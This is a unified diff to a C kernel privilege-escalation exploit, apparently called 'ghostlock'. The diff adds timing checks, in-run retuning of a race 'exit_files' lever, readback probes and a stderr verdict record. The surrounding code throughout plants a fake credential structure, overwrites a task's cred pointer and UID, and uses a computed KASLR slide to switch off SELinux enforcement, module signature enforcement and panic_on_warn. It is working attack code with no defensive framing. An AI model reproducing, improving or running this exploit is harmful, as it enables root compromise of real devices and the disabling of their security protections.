@@ -480,6 +480,16 @@ static unsigned long long g_order_wait_b_ns = 2000000ull;  /* 2 ms */
 #define KILLABLE_EXIT_FILES 13000
 #define EXIT_FILES_MAX 13000
 static int g_exit_files = EXIT_FILES_DEFAULT;
+/* 1 = the lever is fixed (manual profile value or diagnostic env); the
+ * timing verifier then never retunes it. 0 = auto: compiled per-trigger
+ * default and the in-run retune (timer-timing-verifier-plan.md §3.4). */
+static int g_exit_fixed;
+static int g_exit_files_inited;
+static int g_retune_count;
+static int g_timing_terminal_logged;
+/* Verdict on stderr (--verdict-stderr, set by the app service): one record at
+ * the terminal point; a missing reader or a failed write is ignored. */
+static int g_verdict_stderr;
 
 
 static unsigned long long now_ns(void)
@@ -580,6 +590,7 @@ static int wake_cpu(void)
 
 
 static void logf(const char *fmt, ...);
+static void report_verdict(int code);
 static int task_state(int pid);
 
 static void slab_usage(const char *tag)
@@ -689,6 +700,7 @@ static void layout_fail(const char *fmt, ...)
     vprintf(fmt, ap);
     va_end(ap);
     (void)fsync(STDOUT_FILENO);
+    report_verdict(4);
     _exit(4);
 }
 
@@ -706,6 +718,7 @@ static void target_layout_err(const char *fmt, ...)
     va_end(ap);
     (void)fsync(STDOUT_FILENO);
     atomic_store(&g_layout_err, 1);
+    report_verdict(4);
     _exit(4);
 }
 
@@ -3554,10 +3567,24 @@ static void child_restore_signals(void)
     signal(SIGHUP, SIG_DFL);
 }
 
+static void report_verdict(int code)
+{
+    char rec[64];
+    int n;
+
+    if (!g_verdict_stderr)
+        return;
+    g_verdict_stderr = 0;
+    n = snprintf(rec, sizeof rec, "GLKVERDICT 1 %d\n", code);
+    if (n > 0 && n < (int)sizeof rec)
+        (void)write(STDERR_FILENO, rec, (size_t)n);
+}
+
 static void park_forever(const char *why)
 {
     logf("[!] %s -- parking without reap (zombie held)\n", why);
     fflush(stdout);
+    report_verdict(g_timing_terminal_logged ? 5 : 2);
     for (;;)
         pause();
 }
@@ -3570,6 +3597,7 @@ static void hold_forever(void)
 {
     logf("[+] done; fake cred page held by this process until reboot (expected)\n");
     fflush(stdout);
+    report_verdict(0);
     for (;;)
         pause();
 }
@@ -3777,16 +3805,136 @@ struct plant_res
     int d_phase;
     int kill_reason;
     int arm;
+    /* The timing verifier (timer-timing-verifier-plan.md): reaped = waitpid
+     * ran (a store could have happened); timing_miss = the hold-short
+     * predicate rejected the plant; timing carries the measurements. */
+    int reaped;
+    int timing_miss;
+    struct timer_timing timing;
 };
 
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw);
 
+typedef int (*stage_probe_fn)(void *ctx); /* 1 = landed, 0 = not */
+
+static int probe_enforce_off(void *ctx)
+{
+    (void)ctx;
+    return read_enforce_quiet() == 0 ? 1 : 0;
+}
+
+static int probe_panic_on_warn_off(void *ctx)
+{
+    (void)ctx;
+    return read_panic_on_warn() == 0 ? 1 : 0;
+}
+
+static int probe_sig_enforce_off(void *ctx)
+{
+    (void)ctx;
+    return read_sig_enforce_quiet() == 0 ? 1 : 0;
+}
+
+/* The timing stamps, read parent-side from the shared stage page. */
+static struct timer_timing plant_timing(void)
+{
+    struct timer_timing t;
+
+    memset(&t, 0, sizeof(t));
+    if (!g_stage_page)
+        return t;
+    return timer_timing_eval(g_arm_mode,
+                             atomic_load(&g_stage_page->d_phase),
+                             atomic_load(&g_stage_page->t_leader_d),
+                             atomic_load(&g_stage_page->t_h1_end),
+                             atomic_load(&g_stage_page->t_h2_arm),
+                             atomic_load(&g_stage_page->t_h2_queued),
+                             atomic_load(&g_stage_page->t_crash_flag),
+                             atomic_load(&g_stage_page->t_leader_gone),
+                             atomic_load(&g_stage_page->t_h2_end),
+                             atomic_load(&g_stage_page->t_kill),
+                             g_order_wait_b_ns);
+}
+
+static void log_timing_miss(int tag, const struct timer_timing *t)
+{
+    logf("[verify] plant%d timing-miss hold-short hold_us=%llu lever_us=%llu "
+         "margin_us=%lld exit_files=%d\n",
+         tag, t->hold_ns / 1000ull, t->lever_ns / 1000ull,
+         t->margin_ns / 1000, g_exit_files);
+}
+
+static void log_timing_unreturned(int tag, const struct timer_timing *t)
+{
+    logf("[verify] plant%d timing-miss hold-unreturned lever_us=%llu "
+         "exit_files=%d\n",
+         tag, t->lever_ns / 1000ull, g_exit_files);
+}
+
+static void log_timing_terminal(const struct timer_timing *t)
+{
+    if (g_timing_terminal_logged)
+        return;
+    g_timing_terminal_logged = 1;
+    if (t->hold_unreturned)
+    {
+        logf("[!] timing: hold-unreturned at zombie (second hold not "
+             "returned; lever_us=%llu exit_files=%d)\n",
+             t->lever_ns / 1000ull, g_exit_files);
+        return;
+    }
+    if (g_exit_fixed)
+        logf("[!] timing: hold-short, exit_files fixed at %d "
+             "(hold_us=%llu lever_us=%llu)\n",
+             g_exit_files, t->hold_ns / 1000ull, t->lever_ns / 1000ull);
+    else
+        logf("[!] timing: hold-short, retune exhausted "
+             "(hold_us=%llu lever_us=%llu exit_files=%d)\n",
+             t->hold_ns / 1000ull, t->lever_ns / 1000ull, g_exit_files);
+}
+
+/* A timing-rejected plant: the readback probe (if a reap could have written)
+ * wins as ground truth; otherwise retune the exit lever in auto mode.
+ * Returns 1 = accept as landed, 0 = retry. */
+static int timing_after_reject(const struct plant_res *r,
+                               stage_probe_fn probe, void *ctx)
+{
+    if (r->timing.hold_unreturned)
+        return 0;
+    if (r->reaped && probe && probe(ctx) == 1)
+    {
+        logf("[verify] plant readback=landed (timing predictor contradicted; "
+             "readback wins; exit_files=%d)\n", g_exit_files);
+        return 1;
+    }
+    if (TRIGGER == TRIGGER_KILLABLE && !g_exit_fixed &&
+        g_retune_count < (int)TIMER_RETUNE_MAX)
+    {
+        int nf = timer_lever_retune(g_exit_files, r->timing.hold_ns,
+                                    r->timing.lever_ns, g_order_wait_b_ns);
+
+        if (nf != g_exit_files)
+        {
+            logf("[verify] retune exit_files %d->%d (hold_us=%llu lever_us=%llu "
+                 "margin_us=%lld)\n", g_exit_files, nf,
+                 r->timing.hold_ns / 1000ull, r->timing.lever_ns / 1000ull,
+                 r->timing.margin_ns / 1000);
+            g_exit_files = nf;
+            g_retune_count++;
+        }
+    }
+    return 0;
+}
+
 static int stage_write(unsigned long long target, int mode,
                        const char *what, unsigned char *raw,
-                       struct plant_res *out)
+                       struct plant_res *out,
+                       stage_probe_fn probe, void *probe_ctx)
 {
     struct plant_res r;
+    struct timer_timing last = {0};
+    int last_miss = 0;
 
     for (int attempt = 1; attempt <= g_stage_attempts; attempt++)
     {
@@ -3805,8 +3953,30 @@ static int stage_write(unsigned long long target, int mode,
             logf("[-] stage %s failed\n", what);
             return -1;
         }
+        if (r.timing_miss)
         {
-            int next = (TRIGGER == TRIGGER_KILLABLE && g_order)
+            last = r.timing;
+            last_miss = 1;
+            /* hold-unreturned has no measured hold and no retunable lever:
+             * fail closed at once (terminal line below, then park). */
+            if (r.timing.hold_unreturned)
+                break;
+            if (timing_after_reject(&r, probe, probe_ctx))
+            {
+                if (out)
+                    *out = r;
+                return 0;
+            }
+        }
+        else
+        {
+            /* The final failing plant was not a timing miss. */
+            last_miss = 0;
+        }
+        {
+            /* A hold-short miss says nothing about the arm: keep it. */
+            int next = (TRIGGER == TRIGGER_KILLABLE && g_order &&
+                        !r.timing_miss)
                            ? timer_arm_next(g_arm_mode, r.outcome, r.d_phase)
                            : g_arm_mode;
 
@@ -3819,6 +3989,8 @@ static int stage_write(unsigned long long target, int mode,
                 g_arm_mode = next;
         }
     }
+    if (last_miss)
+        log_timing_terminal(&last);
     logf("[-] stage %s exhausted retries\n", what);
     return -1;
 }
@@ -3833,7 +4005,8 @@ static int stage_write(unsigned long long target, int mode,
  * thread_info.cpu on 6.x and thread_info.scs_sp on 5.10. */
 static int vrko_stage_write_zero(void *ctx, unsigned long long addr, const char *what)
 {
-    return stage_write(addr, 0, what, (unsigned char *)ctx, NULL) == 0 ? 0 : -1;
+    return stage_write(addr, 0, what, (unsigned char *)ctx, NULL, NULL,
+                       NULL) == 0 ? 0 : -1;
 }
 
 static int vrko_clear_child(unsigned char *raw, const char *release)
@@ -4298,9 +4471,32 @@ static void plant_env_init(void)
      * killable it is the ordered release's first hold. */
     g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) ||
                  (TRIGGER == TRIGGER_KILLABLE);
-    /* The exit-work lever's per-trigger default; the env below overrides. */
-    g_exit_files = (TRIGGER == TRIGGER_KILLABLE) ? KILLABLE_EXIT_FILES
-                                                 : EXIT_FILES_DEFAULT;
+    /* The exit-work lever is resolved once per run (first plant): env
+     * TIMER_EXIT_FILES > compiled per-trigger default; an explicit env value
+     * is fixed, the default is auto and may be retuned down in-run by the
+     * timing verifier.  Later plants keep the current (possibly retuned)
+     * value. */
+    if (!g_exit_files_inited)
+    {
+        g_exit_files = (TRIGGER == TRIGGER_KILLABLE) ? KILLABLE_EXIT_FILES
+                                                     : EXIT_FILES_DEFAULT;
+        g_exit_fixed = 0;
+        if ((e = getenv("TIMER_EXIT_FILES")))
+        {
+            int v = atoi(e);
+
+            if (v >= 0 && v <= EXIT_FILES_MAX)
+            {
+                g_exit_files = v;
+                g_exit_fixed = 1;
+            }
+        }
+        g_exit_files_inited = 1;
+        if (g_exit_fixed)
+            logf("[+] exit lever: manual %d (fixed)\n", g_exit_files);
+        else
+            logf("[+] exit lever: auto seed=%d (retunable)\n", g_exit_files);
+    }
     g_spray_idle = (TRIGGER == TRIGGER_CORE_STATE);
     g_leader_away = (TRIGGER == TRIGGER_CORE_STATE);
     g_kill_dump = (TRIGGER == TRIGGER_CORE_STATE);
@@ -4347,16 +4543,10 @@ static void plant_env_init(void)
         if (v >= 256 && v <= 60000)
             g_vma_count = v;
     }
-    /* The ordered-release constants are internal and bounded (the plan's B and
-     * the exit-work amount); these overrides exist for the device series and
-     * the checker, not as user-facing knobs. */
-    if ((e = getenv("TIMER_EXIT_FILES")))
-    {
-        int v = atoi(e);
-
-        if (v >= 0 && v <= EXIT_FILES_MAX)
-            g_exit_files = v;
-    }
+    /* The ordered-release constants are internal and bounded (the plan's B;
+     * TIMER_EXIT_FILES was resolved once with the lever above); these
+     * overrides exist for the device series and the checker, not as
+     * user-facing knobs. */
     if ((e = getenv("TIMER_ORDER_B_US")))
     {
         unsigned long long v = strtoull(e, NULL, 10) * 1000ull;
@@ -5297,6 +5487,57 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (g_log_on_victim)
         pin_role(g_cpus.log, "main");
     /*
+     * The timing verifier, early at the zombie point (timer-timing-
+     * verifier-plan.md §3.3).  On the killable trigger two fail-closed
+     * classes are decided here:
+     *   - hold-short (kill >= h2e): the second hold returned before the
+     *     killer's SIGKILL, so the exec read was granted and the successful
+     *     exec already dequeued the timers; only this class is retunable;
+     *   - hold-unreturned (kill && !h2e): the target is already a zombie
+     *     while the second hold has not returned.  The hold was not granted
+     *     over the target's exit (the gate helper is a separate CLONE_VM
+     *     process that may stamp h2e only later), so the late reap-time h2e
+     *     must not be used to accept the plant; fail closed and do not
+     *     retune (no measured hold).
+     * Both fail closed before the burst: no spray, no waitpid, zombie held
+     * like a burst miss, so cleanup_timerqueue() is never entered.
+     */
+    if (TRIGGER == TRIGGER_KILLABLE && si.si_code == CLD_KILLED)
+    {
+        struct timer_timing t = plant_timing();
+
+        if (t.hold_short || t.hold_unreturned)
+        {
+            atomic_store(&g_burst, 1);
+            atomic_store(&g_stop_spray, 1);
+            atomic_store(&g_burst2, 1);
+            for (int i = 0; i < SPRAY_THREADS; i++)
+                pthread_join(th[i], NULL);
+            trace_stop();
+            if (t.hold_unreturned)
+                log_timing_unreturned(tag, &t);
+            else
+                log_timing_miss(tag, &t);
+            res->timing_miss = 1;
+            res->timing = t;
+            res->reaped = 0;
+            res->retry = 1;
+            res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
+            res->arm = g_arm_mode;
+            if (g_stage_page)
+            {
+                res->d_phase = atomic_load(&g_stage_page->d_phase);
+                res->kill_reason = atomic_load(&g_stage_page->kill_reason);
+            }
+            g_held++;
+            free(payload);
+            logf("[-] plant%d timing %s; holding zombie%s\n", tag,
+                 t.hold_unreturned ? "hold-unreturned" : "hold-short",
+                 t.hold_unreturned ? ", not retunable" : ", retryable");
+            return;
+        }
+    }
+    /*
      * The killable trigger dies by the killer's SIGKILL; the core_state
      * trigger dies by the coredump's zap of the shared mm (the crash signal),
      * which waitid reports as CLD_DUMPED.
@@ -5522,6 +5763,34 @@ static void run_plant(unsigned long long target, int tag, int mode,
         wr(TR "/tracing_on", "0"); /* freeze the reap's probe records */
     logf("[+] plant%d reaped status=%#x\n", tag, st);
     log_plant_stage(tag, "reap");
+    {
+        /* Backstop for a zombie whose stamps were incomplete at the early
+         * check.  The reap has already run here; a hold-short plant is safe
+         * to reject because the lock was free at the read, the exec
+         * succeeded and the timers are already dequeued. */
+        struct timer_timing t = plant_timing();
+
+        if (t.hold_short)
+        {
+            log_timing_miss(tag, &t);
+            res->timing_miss = 1;
+            res->timing = t;
+            res->reaped = 1;
+            res->retry = 1;
+            res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
+            res->arm = g_arm_mode;
+            if (g_stage_page)
+            {
+                res->d_phase = atomic_load(&g_stage_page->d_phase);
+                res->kill_reason = atomic_load(&g_stage_page->kill_reason);
+            }
+            logf("[-] plant%d timing hold-short (reap backstop); retryable\n",
+                 tag);
+            free(payload);
+            return;
+        }
+    }
+    res->reaped = 1;
     res->A = V + g_timer_node_off;
     res->ok = 1;
     res->outcome = TIMER_PLANT_OK;
@@ -6170,6 +6439,7 @@ int main(int argc, char **argv)
     const char *profile_path = NULL;
     const char *tuning_path = NULL;
     const char *vr_tag_clear = NULL;
+    int verdict_stderr = 0;
     const char *mode;
     /* The CPU this process started on: for the leak child this is the CPU
      * the execve (and its cred allocation) ran on, sampled before any
@@ -6257,6 +6527,12 @@ int main(int argc, char **argv)
             argi++;
             continue;
         }
+        if (!strcmp(argv[argi], "--verdict-stderr"))
+        {
+            verdict_stderr = 1;
+            argi++;
+            continue;
+        }
         break;
     }
     /* One preference feeds both binaries: the app passes the flag, a CLI run
@@ -6265,6 +6541,7 @@ int main(int argc, char **argv)
         vr_tag_clear = getenv("GHOSTLOCK_VRKO_TAG_CLEAR");
     g_vrko_mode = vrko_mode_parse(vr_tag_clear);
     mode = argi < argc ? argv[argi] : "";
+    g_verdict_stderr = verdict_stderr;
     /* This process becomes the parked holder after a hit; protect its
      * lifetime before anything is planted (a startup-time action, outside
      * the copy/walk window).  `wait` is this binary re-exec'd as the leak
@@ -6469,10 +6746,29 @@ int main(int argc, char **argv)
         if (vrko_clear_child(raw, release))
             park_forever("vr.ko tag clear failed");
         memset(&r, 0, sizeof(r));
-        for (int a = 0; a < 3 && !r.ok; a++)
         {
-            logf("[+] plant attempt %d/3\n", a + 1);
-            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
+            struct timer_timing last = {0};
+            int last_miss = 0;
+
+            for (int a = 0; a < 3 && !r.ok; a++)
+            {
+                logf("[+] plant attempt %d/3\n", a + 1);
+                run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
+                if (!r.ok && r.retry && r.timing_miss)
+                {
+                    last = r.timing;
+                    last_miss = 1;
+                    if (r.timing.hold_unreturned)
+                        break;
+                    (void)timing_after_reject(&r, NULL, NULL);
+                }
+                else if (!r.ok)
+                {
+                    last_miss = 0;
+                }
+            }
+            if (!r.ok && last_miss)
+                log_timing_terminal(&last);
         }
         if (!r.ok)
             park_forever("no successful plant");
@@ -6500,7 +6796,7 @@ int main(int argc, char **argv)
          * irrelevant for the fork/exec handoff.
          */
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
-                        raw, &fc))
+                        raw, &fc, NULL, NULL))
             park_forever("fake cred write failed");
         if (!g_slide)
             park_forever("no KASLR slide");
@@ -6524,7 +6820,7 @@ int main(int argc, char **argv)
                  g_selinux_enforcing_off, g_selinux_initialized_off);
             for (int a = 0; a < 3 && !sel_ok; a++)
             {
-                if (stage_write(st, 3, "selinux_ptr", raw, NULL))
+                if (stage_write(st, 3, "selinux_ptr", raw, NULL, probe_enforce_off, NULL))
                 {
                     /* Every plant in this round drew an even-initialized page
                      * (byte 2 of the page-derived pointer): a fresh round of
@@ -6561,7 +6857,8 @@ int main(int argc, char **argv)
                 for (int a = 0; a < 3 && !sig_ok; a++)
                 {
                     if (stage_write(SIG_ENFORCE_STATIC + g_slide, 0,
-                                    "sig_enforce", raw, NULL))
+                                    "sig_enforce", raw, NULL,
+                                    probe_sig_enforce_off, NULL))
                         break;
                     sig_ok = read_sig_enforce_quiet() == 0;
                     if (!sig_ok)
@@ -6585,7 +6882,8 @@ int main(int argc, char **argv)
             for (int a = 0; a < 3 && !p_ok; a++)
             {
                 if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                                "panic_on_warn", raw, NULL))
+                                "panic_on_warn", raw, NULL,
+                                probe_panic_on_warn_off, NULL))
                     break;
                 p_ok = read_panic_on_warn() == 0;
                 if (!p_ok)
@@ -6613,7 +6911,8 @@ int main(int argc, char **argv)
                 tries = atoi(tv);
             for (int t = 0; t < tries; t++)
             {
-                if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+                if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL, NULL,
+                            NULL))
                     park_forever("fake uid fix failed");
             }
         }
@@ -6679,13 +6978,13 @@ int main(int argc, char **argv)
 
                 memset(&r, 0, sizeof(r));
                 if (stage_write(g_child_task + OFF_TASK_CRED, 2,
-                                "fake_cred_retry", raw, &r))
+                                "fake_cred_retry", raw, &r, NULL, NULL))
                     break;
                 fake_cred_a = r.A;
                 logf("[+] fake cred retry A=%#llx\n", fake_cred_a);
             }
             if (stage_write(fake_cred_a + CRED_UID_OFF, 0,
-                            "fake_uid_retry", raw, NULL))
+                            "fake_uid_retry", raw, NULL, NULL, NULL))
                 break;
             if (write(go_fd, "A", 1) != 1)
                 break;
